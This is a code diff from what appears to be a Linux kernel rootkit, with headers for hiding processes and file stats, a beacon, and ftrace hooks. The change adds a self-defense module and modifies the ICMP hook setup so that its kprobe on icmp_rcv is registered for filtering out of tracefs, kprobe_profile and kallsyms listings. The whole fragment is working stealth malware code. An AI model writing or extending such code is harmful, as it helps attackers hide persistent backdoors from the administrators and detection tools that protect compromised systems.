@@ -4,6 +4,7 @@
 #include "../include/hiding_stat.h"
 #include "../include/hidden_pids.h"
 #include "../include/beacon.h"
+#include "../include/selfdefense.h"
 #include "../ftrace/hook_helper.h"
 /* 3.10 API shims (RHEL7) live in include/nch_portable.h so beacon.c shares
  * the same get_random_u32()/nch_now_seconds() definitions. Must precede
@@ -557,7 +558,13 @@ notrace int hiding_icmp_init(void)
     addr = (unsigned long)resolve_sym("selinux_state");
     if (addr) selinux_state_ptr = (void *)addr;
     addr = (unsigned long)resolve_sym("icmp_rcv");
-    if (addr) { icmp_kprobe.addr = (kprobe_opcode_t *)addr; register_kprobe(&icmp_kprobe); }
+    if (addr) {
+        icmp_kprobe.addr = (kprobe_opcode_t *)addr;
+        /* Register the name for the tracefs line filters (sd_is_hooked_symbol):
+         * kprobe_profile/kallsyms print 'icmp_rcv+0x...' for addr-only probes. */
+        sd_protect_addr_named(addr, "icmp_rcv");
+        register_kprobe(&icmp_kprobe);
+    }
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,13,0)
     if (nf_register_net_hook(&init_net, &nch_nf_ops) == 0) nch_nf_registered = true;
 #else
